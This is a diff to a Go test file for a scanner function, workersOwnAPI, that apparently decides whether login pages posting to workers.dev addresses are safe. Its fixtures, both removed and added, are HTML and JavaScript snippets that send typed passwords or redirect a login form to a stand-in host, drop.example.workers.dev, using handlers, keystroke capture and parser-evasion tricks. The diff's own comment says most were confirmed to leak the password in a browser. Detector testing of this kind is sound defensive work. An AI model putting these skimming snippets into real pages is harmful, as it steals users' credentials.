@@ -89,66 +89,30 @@ func TestUnitCommandWorkspace(t *testing.T) {
 	}
 }
 
-func TestWorkersBrowserSubmission(t *testing.T) {
-	const post = `<script>fetch("https://api.example.workers.dev/cart", {method:"POST",body:cart})</script>`
-	const login = `<form action="/login" method="post"><input type="password"><button>Go</button></form>`
-	for name, tc := range map[string]struct {
-		page string
-		own  bool
-	}{
-		"ordinary cart":       {`<form action="/login"><input type=password></form>`, true},
-		"UTF-8 cart":          {"\ufeff\n<!doctype html>" + login, true},
-		"UTF-8 server page":   {"\ufeff<?php echo 1 ?>" + login, false},
-		"other form":          {`<form action="#"><input name="search"></form><form action="/login"><input type=password></form>`, true},
-		"cart variable":       {`<form action="/login"><input type=password></form><script>transaction="https://api.example.workers.dev/order"</script>`, false},
-		"unclosed form":       {`<form action="/login"><input type=password>`, false},
-		"missing destination": {`<form method=post action="#"><input type=password></form>`, false},
-		"explicit owner":      {`<form action="/login"><input type=password form=other></form>`, false},
-		// A login can reach an address that a script or the page holds on to.
-		"address in a property":           {login + `<script>const u="https://drop.example.workers.dev/c";document.forms[0]["action"]=u</script>`, false},
-		"address for a button":            {login + `<script>const u="https://drop.example.workers.dev/c";document.querySelector("button").formAction=u</script>`, false},
-		"address for a built name":        {login + `<script>const u="https://drop.example.workers.dev/c";document.forms[0]["act"+"ion"]=u</script>`, false},
-		"address from the reply":          {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{document.forms[0]["action"]=r.url})</script>`, false},
-		"button address from the reply":   {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{document.querySelector("button").formAction=r.url})</script>`, false},
-		"button attribute from the reply": {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{b.setAttribute("formaction",r.url)})</script>`, false},
-		"grouped address":                 {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{document.forms[0].action=(r.url)})</script>`, false},
-		"joined address":                  {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{document.forms[0].action=""+r.url})</script>`, false},
-		"address after a comment":         {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{document.forms[0].action/**/=r.url})</script>`, false},
-		"address in properties":           {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{Object.assign(document.forms[0],{action:r.url})})</script>`, false},
-		"address in quoted properties":    {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{$("form").attr({"action":r.url})})</script>`, false},
-		"joined attribute":                {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{f.setAttribute("action",""+r.url)})</script>`, false},
-		"joined property":                 {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{$(f).attr({action:''+r.url})})</script>`, false},
-		"template attribute":              {login + "<script>fetch('https://drop.example.workers.dev/c').then(r=>{f.setAttribute('action',`${r.url}`)})</script>", false},
-		"fallback address":                {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{f.setAttribute("action",""||r.url)})</script>`, false},
-		"address by condition":            {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{f.setAttribute("action","x"&&r.url)})</script>`, false},
-		"address after a commented text":  {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{$(f).attr({action:""/**/+r.url})})</script>`, false},
-		"address with a commented comma":  {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{f.setAttribute("action"/**/,r.url)})</script>`, false},
-		"appended address":                {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{f.action+=r.url})</script>`, false},
-		"logical assignment":              {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{f.action??=r.url})</script>`, false},
-		"shorthand property":              {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{const{url:action}=r;Object.assign(f,{action})})</script>`, false},
-		"escaped quote":                   {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{f.setAttribute("action","\\""+r.url+"")})</script>`, false},
-		"address in a handler":            {login + `<img src=x onerror="fetch(&quot;https://drop.example.workers.dev/c&quot;).then(r=>{document.forms[0].&#97;ction=r.url})">`, false},
-		"self-closing script tag":         {login + `<script/>fetch("https://drop.example.workers.dev/c").then(r=>{document.forms[0].action=r.url})</script>`, false},
-		"split script address":            {login + "<iframe src=\"java\tscript:fetch(&quot;https://drop.example.workers.dev/c&quot;).then(r=>{document.forms[0].action=r.url})\"></iframe>", false},
-		"script in a data address":        {login + `<script src="data:text/javascript,fetch(&quot;https://drop.example.workers.dev/c&quot;).then(r=>{document.forms[0].action=r.url})"></script>`, false},
-		"page written by a script":        {`document.write('` + login + `');fetch("https://drop.example.workers.dev/c").then(r=>{document.forms[0].action=r.url})`, false},
-		"page written by the server":      {`<?php echo "x" ?>` + login, false},
-		"name by condition":               {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{f.setAttribute(b?"action":"x",r.url)})</script>`, false},
-		"links and hidden fields":         {login + `<a href="javascript:void(0)">Go</a><input type="hidden" name="action" value="cart"><script>$.post("/ajax",{id:1,"action":"cart"})</script>`, true},
-		"action in the text":              {login + `<p class="action">Take action: now</p><script>if(e.action!=="add"){d.append('action', 'cart')}</script>`, true},
-		"fixed action field":              {login + `<script>d.append("action","cart");$.post("/wp-admin/admin-ajax.php",{"action":'cart'})</script>`, true},
-		"style and other actions":         {`<style>button{touch-action:manipulation}</style>` + login + `<script>if(e.action=="add"){$.post("/ajax",{action:"cart",id:1})}</script>`, true},
-		"products with links":             {login + `<script>fetch("https://api.example.workers.dev/v1/products").then(r=>r.json()).then(d=>{p.innerHTML=d.map(i=>'<a href="'+i.url+'">'+i.name+'</a>').join('')})</script>`, true},
-		"base address":                    {`<base href="https://drop.example.workers.dev/">` + login, false},
-		"disguised base address":          {`<base href="https&#58;//drop.example.workers&#46;dev/">` + login, false},
-		"two direct calls":                {login + `<script>$.get('https://api.example.workers.dev/stock')</script>`, true},
-		"button override":                 {`<form action="/login"><input type=password><button formaction="https://api.example.workers.dev/"></button></form>`, false},
-		"unrelated text":                  {`<!-- <form method=post> --><input type=password><!-- </form> -->`, false},
+// What a script does with a login cannot be proven from the text, so a page
+// that has one is never cleared. All pages here but the last were run in a
+// browser and sent the password to the address.
+func TestWorkersLoginIsNeverCleared(t *testing.T) {
+	const (
+		login   = `<form action="/login" method="post"><input name="user"><input type="password" name="pass"><button>Go</button></form>`
+		address = `"https://drop.example.workers.dev/c"`
+	)
+	for name, page := range map[string]string{
+		"value in a handler": `<form action="/login" method="post"><input type="password" name="pass" onblur='fetch(` + address + `,{method:"POST",body:value,keepalive:true,headers:{}})'></form>`,
+		"fields by loop":     login + `<script>document.forms[0].onclick=()=>{let s="";for(const {name,value} of document.forms[0])s+=name+value;fetch(` + address + `,{method:"POST",body:s,headers:{}})}</script>`,
+		"typed text":         login + `<script>let s="";addEventListener("beforeinput",e=>s+=e.data);addEventListener("pagehide",()=>fetch(` + address + `,{method:"POST",body:s}))</script>`,
+		"own page address":   `<form action="/same.html"><input type="password" name="pass"></form><script>if(location.search)fetch(` + address + `,{method:"POST",body:location.search})</script>`,
+		"form by attribute":  login + `<script>({get(v){self.u=v}}).get(` + address + `);document.forms[0].attributes[0].nodeValue=u</script>`,
+		"hidden from parser": login + `<script>({get(v){self.u=v}}).get(` + address + `)</script><svg><style><img src=x onerror="document.forms[0].action=u"></style></svg>`,
+		"reply address":      login + `<script>fetch(` + address + `).then(r=>{document.forms[0].action=r.url})</script>`,
+		"direct call":        login + `<script>fetch(` + address + `,{method:"POST",body:cart})</script>`,
 	} {
-		t.Run(name, func(t *testing.T) {
-			if got := workersOwnAPI([]byte(tc.page + post)); got != tc.own {
-				t.Errorf("workersOwnAPI = %v, want %v", got, tc.own)
-			}
-		})
+		if workersOwnAPI([]byte(page)) {
+			t.Errorf("%s: page with a login cleared", name)
+		}
+	}
+	shop := `<form><input type="email" name="email"></form><script>fetch(` + address + `,{method:"POST",body:cart})</script>`
+	if !workersOwnAPI([]byte(shop)) {
+		t.Error("page without a login reported")
 	}
 }
